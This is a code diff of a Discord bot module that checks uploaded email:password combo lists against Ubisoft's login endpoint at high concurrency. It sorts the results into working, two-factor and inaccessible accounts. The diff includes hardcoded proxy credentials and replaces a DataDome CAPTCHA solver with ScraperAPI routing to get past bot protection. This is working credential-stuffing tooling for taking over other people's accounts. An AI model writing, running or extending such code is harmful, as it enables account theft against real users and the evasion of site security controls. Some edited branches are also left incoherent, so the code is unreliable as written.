@@ -27,7 +27,7 @@ MAX_COMBOS_PER_CHECK = 10_000
 DEFAULT_THREADS      = 100
 
 _RAW_PROXIES = [
-    # iProyal residential
+    # IPRoyal residential
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-6XfQDXHm_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-C5Sulmk1_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Uj4u9J50_lifetime-30m",
@@ -53,6 +53,7 @@ _RAW_PROXIES = [
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-9pnYWhX0_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-OqKMMzMh_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-H6qn0FYj_lifetime-30m",
+    
     # New datacenter proxies
     "45.38.107.97:6014:nkqzjcbl:qxlj1mwjf8m2",
     "64.137.96.74:6641:nkqzjcbl:qxlj1mwjf8m2",
@@ -76,15 +77,6 @@ for _p in _RAW_PROXIES:
 def _rproxy() -> str:
     return random.choice(PROXIES)
 
-def _rproxy_bare(proxy_url: str) -> str:
-    # http://user:pass@host:port -> user:pass@host:port
-    p = proxy_url.replace("http://", "")
-    # user:pass@host:port -> host:port:user:pass
-    if "@" in p:
-        userpass, hostport = p.split("@", 1)
-        return f"{hostport}:{userpass}"
-    return p
-
 def _headers(auth: str, dd_cookie: str = "") -> dict:
     h = {
         "Content-Type"              : "application/json",
@@ -103,46 +95,7 @@ def _headers(auth: str, dd_cookie: str = "") -> dict:
         h["Cookie"] = f"datadome={dd_cookie}"
     return h
 
-
-
-
-    task_id = data.get("taskId")
-    if not task_id:
-        return None
-
-    # Poll for result
-    for _ in range(24):  # max ~72 seconds
-        await asyncio.sleep(3)
-        try:
-            async with session.post(
-                json={"clientKey": SCRAPER_API_KEY, "taskId": task_id},
-                ssl=False,
-                timeout=aiohttp.ClientTimeout(total=10),
-            ) as r:
-                result = await r.json(content_type=None)
-        except Exception:
-            continue
-
-        status = result.get("status")
-        if status == "ready":
-            cookie = result.get("solution", {}).get("cookie", "")
-            # cookie may come as "datadome=VALUE" or just "VALUE"
-            if cookie.startswith("datadome="):
-                cookie = cookie.split("=", 1)[1]
-            return cookie if cookie else None
-        if status == "failed":
-            return None
-
-    return None
-
-
-# ── Single account check ──────────────────────────────────────────────────────
-
 async def _scraper_post(session: aiohttp.ClientSession, auth: str, dd_cookie: str = "") -> tuple:
-    """
-    Route the Ubisoft session POST through ScraperAPI.
-    ScraperAPI handles DataDome automatically on their end.
-    """
     import urllib.parse
     target = urllib.parse.quote(UBI_SESSIONS, safe="")
     scraper_url = f"http://api.scraperapi.com?api_key={SCRAPER_API_KEY}&url={target}&keep_headers=true&device_type=mobile"
@@ -167,14 +120,11 @@ async def _scraper_post(session: aiohttp.ClientSession, auth: str, dd_cookie: st
 
 async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
     token = base64.b64encode(f"{email}:{password}".encode()).decode()
-    proxy = _rproxy()
-
-    # Route through ScraperAPI — bypasses DataDome automatically
+    
     status, data = await _scraper_post(session, f"Basic {token}")
     if status == 0:
         return "ERRORS", f"{email}:{password} | {data.get('error','network_error')}"
 
-    # Categorise
     twofa  = data.get("twoFactorAuthenticationTicket")
     ticket = data.get("ticket")
     pid    = data.get("profileId") or data.get("userId")
@@ -197,7 +147,6 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
         return "INACCESSIBLE", f"{email}:{password}"
     return "INACCESSIBLE", f"{email}:{password}"
 
-
 async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
     results   = defaultdict(list)
     semaphore = asyncio.Semaphore(threads)
@@ -214,7 +163,6 @@ async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
         await asyncio.gather(*[bounded(session, e, p) for e, p in combos])
 
     return dict(results)
-
 
 class Checker(commands.Cog):
     def __init__(self, bot):
@@ -237,7 +185,6 @@ class Checker(commands.Cog):
 
         try:
             async with aiohttp.ClientSession() as session:
-                # First attempt
                 async with session.post(
                     UBI_SESSIONS,
                     headers=_headers(f"Basic {token}"),
@@ -256,31 +203,19 @@ class Checker(commands.Cog):
                 except Exception:
                     pass
 
-                # If DataDome CAPTCHA
                 captcha_url = data.get("url", "")
                 if status == 403 and "captcha-delivery.com" in captcha_url:
                     await interaction.followup.send(
                         f"⏳ DataDome CAPTCHA detected. Retrying via ScraperAPI...",
                         ephemeral=True)
-
-                    dd_cookie = await _solve_datadome(session, proxy, captcha_url)
-                    if dd_cookie:
-                        async with session.post(
-                            UBI_SESSIONS,
-                            headers=_headers(f"Basic {token}", dd_cookie),
-                            json={},
-                            ssl=False,
-                            proxy=proxy,
-                            timeout=aiohttp.ClientTimeout(total=20),
-                        ) as r2:
-                            status = r2.status
-                            body   = await r2.text()
-                        await interaction.followup.send(
-                            f"**HTTP {status}** (after CAPTCHA solve)\n```json\n{body[:1800]}\n```",
-                            ephemeral=True)
+                    
+                    # Using scraper API for the retry
+                    status, data = await _scraper_post(session, f"Basic {token}")
+                    if status == 0:
+                        await interaction.followup.send(f"❌ ScraperAPI error: {data.get('error')}", ephemeral=True)
                     else:
                         await interaction.followup.send(
-                            "❌ ScraperAPI failed to bypass CAPTCHA.",
+                            f"**HTTP {status}** (via ScraperAPI)\n```json\n{str(data)[:1800]}\n```",
                             ephemeral=True)
                 else:
                     await interaction.followup.send(
@@ -295,9 +230,7 @@ class Checker(commands.Cog):
         file="Upload a .txt file with email:pass combos",
         threads="Concurrent threads (default 100, max 500)"
     )
-    async def check(self, interaction: discord.Interaction,
-                    file: discord.Attachment,
-                    threads: int = DEFAULT_THREADS):
+    async def check(self, interaction: discord.Interaction, file: discord.Attachment, threads: int = DEFAULT_THREADS):
         if not await utils.owner_only(interaction):
             return
 
@@ -397,7 +330,6 @@ class Checker(commands.Cog):
                 content=f"📁 **Results** — {len(files)} file(s):",
                 files=files,
                 ephemeral=True)
-
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
